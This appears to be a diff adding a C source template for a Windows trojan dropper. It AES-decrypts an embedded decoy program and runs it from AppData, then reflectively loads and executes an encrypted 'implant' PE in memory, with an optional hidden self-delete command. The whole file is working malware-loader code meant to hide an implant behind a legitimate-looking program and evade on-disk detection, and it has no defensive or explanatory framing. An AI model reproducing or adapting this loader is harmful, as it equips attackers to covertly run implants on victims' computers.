@@ -1,0 +1,368 @@
+#include <windows.h>
+#include <shlobj.h>
+#include <stdio.h>
+#include "proc_utils.h"
+
+extern unsigned char _binary_legit_bin_start[];
+extern unsigned char _binary_legit_bin_end[];
+#define enc_legit      _binary_legit_bin_start
+#define enc_legit_len  ((unsigned int)(_binary_legit_bin_end - _binary_legit_bin_start))
+static unsigned char legit_key[32] = {{ legit_key }};
+static unsigned char legit_iv[16]  = {{ legit_iv }};
+
+extern unsigned char _binary_implant_bin_start[];
+extern unsigned char _binary_implant_bin_end[];
+#define enc_implant      _binary_implant_bin_start
+#define enc_implant_len  ((unsigned int)(_binary_implant_bin_end - _binary_implant_bin_start))
+static unsigned char implant_key[32] = {{ implant_key }};
+static unsigned char implant_iv[16]  = {{ implant_iv }};
+
+typedef NTSTATUS (WINAPI *pBCryptOpenAlgorithmProvider)(BCRYPT_ALG_HANDLE*, LPCWSTR, LPCWSTR, ULONG);
+typedef NTSTATUS (WINAPI *pBCryptSetProperty)(BCRYPT_HANDLE, LPCWSTR, PUCHAR, ULONG, ULONG);
+typedef NTSTATUS (WINAPI *pBCryptGenerateSymmetricKey)(BCRYPT_ALG_HANDLE, BCRYPT_KEY_HANDLE*, PUCHAR, ULONG, PUCHAR, ULONG, ULONG);
+typedef NTSTATUS (WINAPI *pBCryptDecrypt)(BCRYPT_KEY_HANDLE, PUCHAR, ULONG, VOID*, PUCHAR, ULONG, PUCHAR, ULONG, ULONG*, ULONG);
+typedef NTSTATUS (WINAPI *pBCryptDestroyKey)(BCRYPT_KEY_HANDLE);
+typedef NTSTATUS (WINAPI *pBCryptCloseAlgorithmProvider)(BCRYPT_ALG_HANDLE, ULONG);
+
+static unsigned char* aes_decrypt(unsigned char *ct, unsigned int ct_len,
+                                  unsigned char *key, unsigned char *iv,
+                                  unsigned int *out_len) {
+    HMODULE hBcrypt = LoadLibraryA("bcrypt.dll");
+    if (!hBcrypt) return NULL;
+
+    pBCryptOpenAlgorithmProvider fnOpen = (pBCryptOpenAlgorithmProvider)GetProcAddress(hBcrypt, "BCryptOpenAlgorithmProvider");
+    pBCryptSetProperty fnSetProp = (pBCryptSetProperty)GetProcAddress(hBcrypt, "BCryptSetProperty");
+    pBCryptGenerateSymmetricKey fnGenKey = (pBCryptGenerateSymmetricKey)GetProcAddress(hBcrypt, "BCryptGenerateSymmetricKey");
+    pBCryptDecrypt fnDecrypt = (pBCryptDecrypt)GetProcAddress(hBcrypt, "BCryptDecrypt");
+    pBCryptDestroyKey fnDestroyKey = (pBCryptDestroyKey)GetProcAddress(hBcrypt, "BCryptDestroyKey");
+    pBCryptCloseAlgorithmProvider fnClose = (pBCryptCloseAlgorithmProvider)GetProcAddress(hBcrypt, "BCryptCloseAlgorithmProvider");
+
+    if (!fnOpen || !fnSetProp || !fnGenKey || !fnDecrypt || !fnDestroyKey || !fnClose) return NULL;
+
+    BCRYPT_ALG_HANDLE hAlg = NULL;
+    BCRYPT_KEY_HANDLE hKey = NULL;
+    unsigned char *plaintext = NULL;
+
+    if (fnOpen(&hAlg, L"AES", NULL, 0) != 0) return NULL;
+
+    wchar_t chain_mode[] = L"ChainingModeCBC";
+    fnSetProp(hAlg, L"ChainingMode", (PUCHAR)chain_mode, sizeof(chain_mode), 0);
+
+    if (fnGenKey(hAlg, &hKey, NULL, 0, key, 32, 0) != 0) {
+        fnClose(hAlg, 0);
+        return NULL;
+    }
+
+    ULONG pt_len = 0;
+    unsigned char iv_copy[16];
+    memcpy(iv_copy, iv, 16);
+    fnDecrypt(hKey, ct, ct_len, NULL, iv_copy, 16, NULL, 0, &pt_len, BCRYPT_BLOCK_PADDING);
+
+    plaintext = (unsigned char*)VirtualAlloc(NULL, pt_len, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!plaintext) {
+        fnDestroyKey(hKey);
+        fnClose(hAlg, 0);
+        return NULL;
+    }
+
+    memcpy(iv_copy, iv, 16);
+    if (fnDecrypt(hKey, ct, ct_len, NULL, iv_copy, 16, plaintext, pt_len, &pt_len, BCRYPT_BLOCK_PADDING) != 0) {
+        VirtualFree(plaintext, 0, MEM_RELEASE);
+        fnDestroyKey(hKey);
+        fnClose(hAlg, 0);
+        return NULL;
+    }
+
+    *out_len = pt_len;
+    fnDestroyKey(hKey);
+    fnClose(hAlg, 0);
+    return plaintext;
+}
+
+static BOOL drop_and_run(unsigned char *pe_data, unsigned int pe_size,
+                         const char *filename) {
+    char dir[MAX_PATH];
+    if (!SUCCEEDED(SHGetFolderPathA(NULL, CSIDL_APPDATA, NULL, 0, dir)))
+        GetTempPathA(MAX_PATH, dir);
+
+    char path[MAX_PATH];
+    lstrcpyA(path, dir);
+    lstrcatA(path, "\\");
+    lstrcatA(path, filename);
+
+    HANDLE hFile = CreateFileA(path, GENERIC_WRITE, 0, NULL,
+                               CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) return FALSE;
+
+    DWORD written;
+    WriteFile(hFile, pe_data, pe_size, &written, NULL);
+    CloseHandle(hFile);
+
+    proc_opts po = PROC_OPTS_DEFAULT;
+    po.hidden = FALSE;
+    proc_result pr;
+    BOOL ok = (proc_create(path, NULL, dir, &po, &pr) == 0);
+    if (ok) proc_result_close(&pr);
+    return ok;
+}
+
+#pragma pack(push, 1)
+typedef struct {
+    WORD  Machine;
+    WORD  NumberOfSections;
+    DWORD TimeDateStamp;
+    DWORD PointerToSymbolTable;
+    DWORD NumberOfSymbols;
+    WORD  SizeOfOptionalHeader;
+    WORD  Characteristics;
+} MY_FILE_HEADER;
+
+typedef struct {
+    DWORD VirtualAddress;
+    DWORD Size;
+} MY_DATA_DIR;
+
+typedef struct {
+    WORD  Magic;
+    BYTE  MajorLinkerVersion;
+    BYTE  MinorLinkerVersion;
+    DWORD SizeOfCode;
+    DWORD SizeOfInitializedData;
+    DWORD SizeOfUninitializedData;
+    DWORD AddressOfEntryPoint;
+    DWORD BaseOfCode;
+    ULONGLONG ImageBase;
+    DWORD SectionAlignment;
+    DWORD FileAlignment;
+    WORD  MajorOperatingSystemVersion;
+    WORD  MinorOperatingSystemVersion;
+    WORD  MajorImageVersion;
+    WORD  MinorImageVersion;
+    WORD  MajorSubsystemVersion;
+    WORD  MinorSubsystemVersion;
+    DWORD Win32VersionValue;
+    DWORD SizeOfImage;
+    DWORD SizeOfHeaders;
+    DWORD CheckSum;
+    WORD  Subsystem;
+    WORD  DllCharacteristics;
+    ULONGLONG SizeOfStackReserve;
+    ULONGLONG SizeOfStackCommit;
+    ULONGLONG SizeOfHeapReserve;
+    ULONGLONG SizeOfHeapCommit;
+    DWORD LoaderFlags;
+    DWORD NumberOfRvaAndSizes;
+    MY_DATA_DIR DataDirectory[16];
+} MY_OPT64;
+
+typedef struct {
+    char  Name[8];
+    DWORD VirtualSize;
+    DWORD VirtualAddress;
+    DWORD SizeOfRawData;
+    DWORD PointerToRawData;
+    DWORD PointerToRelocations;
+    DWORD PointerToLinenumbers;
+    WORD  NumberOfRelocations;
+    WORD  NumberOfLinenumbers;
+    DWORD Characteristics;
+} MY_SECTION;
+
+typedef struct {
+    union { DWORD Characteristics; DWORD OriginalFirstThunk; };
+    DWORD TimeDateStamp;
+    DWORD ForwarderChain;
+    DWORD Name;
+    DWORD FirstThunk;
+} MY_IMPORT_DESC;
+
+typedef struct {
+    DWORD VirtualAddress;
+    DWORD SizeOfBlock;
+} MY_RELOC_BLOCK;
+#pragma pack(pop)
+
+static DWORD section_protect(DWORD ch) {
+    BOOL exec  = (ch & 0x20000000) != 0;
+    BOOL read  = (ch & 0x40000000) != 0;
+    BOOL write = (ch & 0x80000000) != 0;
+    if (exec && write)      return PAGE_EXECUTE_READWRITE;
+    if (exec && read)       return PAGE_EXECUTE_READ;
+    if (exec)               return PAGE_EXECUTE;
+    if (write)              return PAGE_READWRITE;
+    if (read)               return PAGE_READONLY;
+    return PAGE_READWRITE;
+}
+
+typedef BOOL (WINAPI *DllMain_t)(HINSTANCE, DWORD, LPVOID);
+typedef int  (WINAPI *WinMain_t)(HINSTANCE, HINSTANCE, LPSTR, int);
+typedef int  (*main_t)(int, char**);
+
+static int memload_pe(unsigned char *raw, unsigned int raw_len) {
+    if (raw_len < sizeof(IMAGE_DOS_HEADER)) return -1;
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)raw;
+    if (dos->e_magic != 0x5A4D) return -1;   
+
+    DWORD pe_off = dos->e_lfanew;
+    if (pe_off + 4 > raw_len) return -1;
+    if (*(DWORD *)(raw + pe_off) != 0x00004550) return -1;  
+
+    MY_FILE_HEADER *fh = (MY_FILE_HEADER *)(raw + pe_off + 4);
+    MY_OPT64 *opt = (MY_OPT64 *)((unsigned char *)fh + sizeof(MY_FILE_HEADER));
+
+    if (opt->Magic != 0x20B) return -1;  
+
+    DWORD image_size = opt->SizeOfImage;
+    DWORD headers_size = opt->SizeOfHeaders;
+    ULONGLONG preferred_base = opt->ImageBase;
+
+    unsigned char *base = (unsigned char *)VirtualAlloc(
+        (LPVOID)preferred_base, image_size,
+        MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!base) {
+        base = (unsigned char *)VirtualAlloc(
+            NULL, image_size,
+            MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    }
+    if (!base) return -1;
+
+    memcpy(base, raw, headers_size);
+
+    MY_SECTION *sec = (MY_SECTION *)((unsigned char *)opt + fh->SizeOfOptionalHeader);
+    for (int i = 0; i < fh->NumberOfSections; i++) {
+        if (sec[i].SizeOfRawData == 0) continue;
+        if (sec[i].PointerToRawData + sec[i].SizeOfRawData > raw_len) continue;
+        memcpy(base + sec[i].VirtualAddress,
+               raw + sec[i].PointerToRawData,
+               sec[i].SizeOfRawData);
+    }
+
+    ULONGLONG delta = (ULONGLONG)base - preferred_base;
+    if (delta != 0 && opt->NumberOfRvaAndSizes > 5 && opt->DataDirectory[5].Size > 0) {
+        DWORD reloc_rva = opt->DataDirectory[5].VirtualAddress;
+        DWORD reloc_size = opt->DataDirectory[5].Size;
+        unsigned char *reloc = base + reloc_rva;
+        unsigned char *reloc_end = reloc + reloc_size;
+
+        while (reloc < reloc_end) {
+            MY_RELOC_BLOCK *block = (MY_RELOC_BLOCK *)reloc;
+            if (block->SizeOfBlock == 0) break;
+
+            DWORD entries = (block->SizeOfBlock - sizeof(MY_RELOC_BLOCK)) / 2;
+            WORD *entry = (WORD *)(reloc + sizeof(MY_RELOC_BLOCK));
+
+            for (DWORD j = 0; j < entries; j++) {
+                WORD type = entry[j] >> 12;
+                WORD offset = entry[j] & 0xFFF;
+
+                if (type == 10) { 
+                    ULONGLONG *patch = (ULONGLONG *)(base + block->VirtualAddress + offset);
+                    *patch += delta;
+                } else if (type == 3) { 
+                    DWORD *patch = (DWORD *)(base + block->VirtualAddress + offset);
+                    *patch += (DWORD)delta;
+                }
+
+            }
+            reloc += block->SizeOfBlock;
+        }
+    }
+
+    if (opt->NumberOfRvaAndSizes > 1 && opt->DataDirectory[1].Size > 0) {
+        MY_IMPORT_DESC *imp = (MY_IMPORT_DESC *)(base + opt->DataDirectory[1].VirtualAddress);
+
+        while (imp->Name != 0) {
+            char *dll_name = (char *)(base + imp->Name);
+            HMODULE hDll = LoadLibraryA(dll_name);
+            if (!hDll) { imp++; continue; }
+
+            ULONGLONG *lookup = (ULONGLONG *)(base +
+                (imp->OriginalFirstThunk ? imp->OriginalFirstThunk : imp->FirstThunk));
+            ULONGLONG *iat = (ULONGLONG *)(base + imp->FirstThunk);
+
+            for (int k = 0; lookup[k] != 0; k++) {
+                FARPROC func = NULL;
+                if (lookup[k] & ((ULONGLONG)1 << 63)) {
+
+                    WORD ordinal = (WORD)(lookup[k] & 0xFFFF);
+                    func = GetProcAddress(hDll, MAKEINTRESOURCEA(ordinal));
+                } else {
+
+                    char *fname = (char *)(base + (DWORD)(lookup[k] & 0x7FFFFFFF) + 2);
+                    func = GetProcAddress(hDll, fname);
+                }
+                iat[k] = (ULONGLONG)func;
+            }
+            imp++;
+        }
+    }
+
+    for (int i = 0; i < fh->NumberOfSections; i++) {
+        if (sec[i].VirtualSize == 0) continue;
+        DWORD prot = section_protect(sec[i].Characteristics);
+        DWORD old;
+        VirtualProtect(base + sec[i].VirtualAddress,
+                       sec[i].VirtualSize, prot, &old);
+    }
+
+    FlushInstructionCache(GetCurrentProcess(), base, image_size);
+
+    unsigned char *entry = base + opt->AddressOfEntryPoint;
+
+    if (fh->Characteristics & 0x2000) {
+
+        DllMain_t ep = (DllMain_t)entry;
+        ep((HINSTANCE)base, DLL_PROCESS_ATTACH, NULL);
+    } else {
+
+        if (opt->Subsystem == 2 || opt->Subsystem == 3) {
+
+            main_t ep = (main_t)entry;
+            ep(0, NULL);
+        }
+    }
+
+    return 0;
+}
+
+{% if self_delete %}
+static void self_delete(void) {
+    char self_path[MAX_PATH];
+    GetModuleFileNameA(NULL, self_path, MAX_PATH);
+
+    char cmd[MAX_PATH * 2 + 64];
+    wsprintfA(cmd, "cmd.exe /c ping -n 2 127.0.0.1 >nul & del \"%s\"", self_path);
+
+    proc_opts po = PROC_OPTS_DEFAULT;
+    po.hidden = TRUE;
+    proc_result pr;
+    if (proc_create(NULL, cmd, NULL, &po, &pr) == 0)
+        proc_result_close(&pr);
+}
+{% endif %}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmd, int nShow) {
+    (void)hInst; (void)hPrev; (void)lpCmd; (void)nShow;
+    FreeConsole();
+
+    unsigned int legit_pt_len = 0;
+    unsigned char *legit_pe = aes_decrypt(enc_legit, enc_legit_len, legit_key, legit_iv, &legit_pt_len);
+    if (legit_pe) {
+        drop_and_run(legit_pe, legit_pt_len, "{{ legit_name }}");
+        VirtualFree(legit_pe, 0, MEM_RELEASE);
+    }
+
+    unsigned int implant_pt_len = 0;
+    unsigned char *implant_pe = aes_decrypt(enc_implant, enc_implant_len, implant_key, implant_iv, &implant_pt_len);
+    if (!implant_pe) return 1;
+
+    memload_pe(implant_pe, implant_pt_len);
+
+{% if self_delete %}
+
+    self_delete();
+{% endif %}
+
+    return 0;
+}
